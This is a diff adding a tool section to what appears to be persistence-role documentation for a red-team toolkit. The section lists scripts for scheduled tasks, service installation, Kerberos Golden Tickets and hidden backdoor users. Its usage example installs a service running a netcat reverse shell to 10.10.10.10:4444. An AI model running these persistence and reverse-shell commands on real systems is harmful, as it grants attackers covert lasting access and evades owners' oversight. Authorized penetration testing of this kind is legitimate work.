@@ -59,6 +59,26 @@ Create mechanisms that allow re-access to the environment even after:
 
 ---
 
+## Available Scripts & Tools
+
+Scripts located in `../../scripts/roles/persistence/`:
+
+| Script | Description |
+|--------|-------------|
+| `sched-task.sh` | Create scheduled task persistence |
+| `service-install.sh` | Install systemd/Windows service |
+| `golden-ticket.sh` | Generate Golden Ticket (Kerberos) |
+| `backdoor-user.sh` | Create hidden backdoor user |
+| `cleanup-list.sh` | Track persistence for removal |
+
+Usage:
+```bash
+# Example: Install service persistence
+../../scripts/roles/persistence/service-install.sh myservice "/bin/nc -e /bin/bash 10.10.10.10 4444"
+```
+
+---
+
 ## Related Documentation
 
 - **[AGENTS.md](../../AGENTS.md)**
